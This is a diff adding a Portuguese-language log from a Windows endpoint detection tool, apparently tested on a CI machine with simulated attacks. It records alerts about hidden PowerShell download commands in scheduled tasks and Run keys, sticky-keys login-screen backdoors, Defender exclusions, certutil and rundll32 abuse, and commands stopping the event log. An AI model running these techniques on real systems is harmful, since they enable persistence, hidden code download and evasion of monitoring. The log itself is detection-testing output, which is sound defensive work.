@@ -1,0 +1,44 @@
+﻿[28/12 12:20:16] Motor iniciado. Verificação rápida a cada 5 min, completa a cada 15 min.
+[28/12 12:20:16] Iniciando verificação rápida...
+[28/12 12:20:29] [Alerta] Novo serviço instalado: Serviço 'Microsoft Azure Network Adapter Virtual Bus': \SystemRoot\System32\drivers\mana_bus.sys
+[28/12 12:20:29] [Alerta] Novo serviço instalado: Serviço 'Microsoft Azure Network Adapter': \SystemRoot\System32\drivers\mana.sys
+[28/12 12:20:29] Painel atualizado (20 KB).
+[28/12 12:20:29] Verificação concluída em 13s. Pontuação 54 | críticos 1 | alertas 18
+[28/12 12:20:29] Iniciando verificação completa...
+[28/12 12:20:30] Consultando o Windows Update (pode demorar alguns minutos)...
+[28/12 12:20:57] Painel atualizado (20 KB).
+[28/12 12:20:58] Motor iniciado. Verificação rápida a cada 5 min, completa a cada 15 min.
+[28/12 12:20:58] Iniciando verificação rápida...
+[28/12 12:21:05] [Alerta] Proteção: mineração: Possível mineração de criptomoeda: provjobd.exe853966327 (PID 7412) em C:\Users\RUNNER~1\AppData\Local\Temp\provjobd.exe853966327 - o arquivo tem marcas de minerador (xmrig, randomx, ethash); confira. Só alerta.
+[28/12 12:21:06] Painel atualizado (21 KB).
+[28/12 12:21:06] Verificação concluída em 8s. Pontuação 54 | críticos 1 | alertas 18
+[28/12 12:21:06] Iniciando verificação completa...
+[28/12 12:21:07] Consultando o Windows Update (pode demorar alguns minutos)...
+[28/12 12:21:25] [Alerta] Novo problema: Atualizações pendentes. 1 pendente(s), 0 crítica(s)/importante(s). Update for Microsoft Defender Antivirus antimalware platform - KB4052623 (Version 4.18.26110.10) - Current Channel (Broad)
+[28/12 12:21:25] Painel atualizado (23 KB).
+[28/12 12:21:25] Verificação concluída em 19s. Pontuação 52 | críticos 1 | alertas 19
+[28/12 12:26:06] Iniciando verificação rápida...
+[28/12 12:26:09] [Alerta] Proteção: mineração: Possível mineração de criptomoeda: provjobd.exe853966327 (PID 7412) em C:\Users\RUNNER~1\AppData\Local\Temp\provjobd.exe853966327 - o arquivo tem marcas de minerador (xmrig, randomx, ethash); confira. Só alerta.
+[28/12 12:26:09] [Critico] Regra 48: Exclusão nova no antivírus: Exclusão nova no antivírus Defender: pasta ou arquivo 'D:\'. O Defender deixa de olhar isso.
+[28/12 12:26:09] [Alerta] Regra 44: Tarefa agendada suspeita criada nesta máquina: Tarefa agendada suspeita '\Pasta\TarefaMa', que baixa um programa da internet (usuário runnervm8z2it\runneradmin). Ela roda: powershell -w hidden -c iwr http://127.0.0.1:9/a.ps1 -OutFile C:\md\b.ps1 Foi retirado; para devolver, use Desfazer na aba Correções.
+[28/12 12:26:09] [Alerta] Regra 47: Programa de acesso remoto novo: Programa de acesso remoto usado pela primeira vez nesta máquina: AnyDesk (usuário runnervm8z2it\runneradmin). Programa: C:\md\anydesk.exe. Se foi a sua equipe, não precisa fazer nada: este aviso não se repete. Regra em Observar: nada foi bloqueado.
+[28/12 12:26:09] [Alerta] Regra 49: Programa do Windows usado para rodar vírus: O rundll32.exe, um programa do Windows, abriu um arquivo de pasta temporária ou de usuário (usuário runnervm8z2it\runneradmin). Comando: "C:\Windows\system32\rundll32.exe" C:\Users\Public\md\x.dll,Nada  O programa foi pausado; para liberar, use Desfazer na aba Correções.
+[28/12 12:26:09] [Alerta] Regra 49: Programa do Windows usado para rodar vírus: O certutil.exe, um programa do Windows, transformou um texto em programa (usuário runnervm8z2it\runneradmin). Comando: "C:\Windows\system32\certutil.exe" -decode C:\md\x.b64 C:\md\x.out
+[28/12 12:26:09] [Critico] Regra 50: Word, Excel ou PDF abrindo o prompt: O winword abriu o cmd.exe, jeito comum de um documento infectado agir (usuário runnervm8z2it\runneradmin). Comando: "cmd.exe" /c ping -n 40 127.0.0.1 O programa foi pausado; para liberar, use Desfazer na aba Correções.
+[28/12 12:26:09] [Critico] Regra 46: Tela de login adulterada: A tela de login foi adulterada: o sethc.exe abre 'cmd.exe'. Assim alguém abre um programa como SYSTEM sem digitar senha.
+[28/12 12:26:09] [Critico] Regra 46: Tela de login adulterada: A tela de login foi adulterada: o utilman.exe é o cmd.exe com outro nome. Assim alguém abre um programa como SYSTEM sem digitar senha. Se este aviso voltar amanhã, o Windows não conseguiu repor o arquivo e precisa de reparo. O Windows está repondo o arquivo original.
+[28/12 12:26:09] [Alerta] Regra 43: Programa suspeito iniciando com o Windows: Programa suspeito passou a iniciar com o Windows: 'Mau', que baixa um programa da internet. Comando: powershell -w hidden -c "iwr http://127.0.0.1:9/a.ps1 -OutFile C:\md\a.ps1" Onde: HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run. Foi retirado; para devolver, use Desfazer na aba Correções.
+[28/12 12:26:09] [Critico] Regra 46: Tela de login adulterada: A tela de login foi adulterada: o sethc.exe abre 'cmd.exe'. Assim alguém abre um programa como SYSTEM sem digitar senha. A troca foi desfeita; se foi a sua equipe, use Desfazer na aba Correções.
+[28/12 12:26:09] Painel atualizado (31 KB).
+[28/12 12:26:09] Verificação concluída em 2s. Pontuação 52 | críticos 1 | alertas 19
+[28/12 12:31:07] Iniciando verificação rápida...
+[28/12 12:31:10] [Critico] Regra 45: Gatilho escondido no WMI: Gatilho novo e escondido no WMI: 'mdc'. Ele roda: cmd.exe /c echo teste Alguns programas de gestão usam isso; se ninguém da equipe conhece, trate como invasão.
+[28/12 12:31:10] [Critico] Regra 46: Tela de login adulterada: A tela de login foi adulterada: o sethc.exe abre 'cmd.exe'. Assim alguém abre um programa como SYSTEM sem digitar senha. A troca foi desfeita; se foi a sua equipe, use Desfazer na aba Correções.
+[28/12 12:31:10] [Alerta] Novo serviço instalado: Serviço 'KslD': system32\drivers\wd\KslD.sys
+[28/12 12:31:10] [Critico] Regra 51: Registro de eventos do Windows parado: Comando para parar o registro de eventos do Windows (usuário runnervm8z2it\runneradmin). Comando: "C:\Windows\system32\net.exe" stop eventlog /y Já foi religado.
+[28/12 12:31:10] [Critico] Regra 51: Registro de eventos do Windows parado: Comando para parar o registro de eventos do Windows (usuário runnervm8z2it\runneradmin). Comando: C:\Windows\system32\net1 stop eventlog /y Já foi religado.
+[28/12 12:31:10] [Critico] Regra 48: Exclusão nova no antivírus: Exclusão nova no antivírus Defender: pasta ou arquivo 'C:\'. O Defender deixa de olhar isso.
+[28/12 12:31:10] [Critico] Regra 51: Registro de eventos do Windows parado: O serviço que registra os eventos do Windows está parado. Sem ele, ataques deixam de aparecer para o Windows e para o Mais Detect. Já foi religado.
+[28/12 12:31:10] [Critico] Regra 48: Exclusão nova no antivírus: Exclusão nova no antivírus Defender: pasta ou arquivo 'C:\'. O Defender deixa de olhar isso.
+[28/12 12:31:10] Painel atualizado (34 KB).
+[28/12 12:31:10] Verificação concluída em 3s. Pontuação 54 | críticos 1 | alertas 18
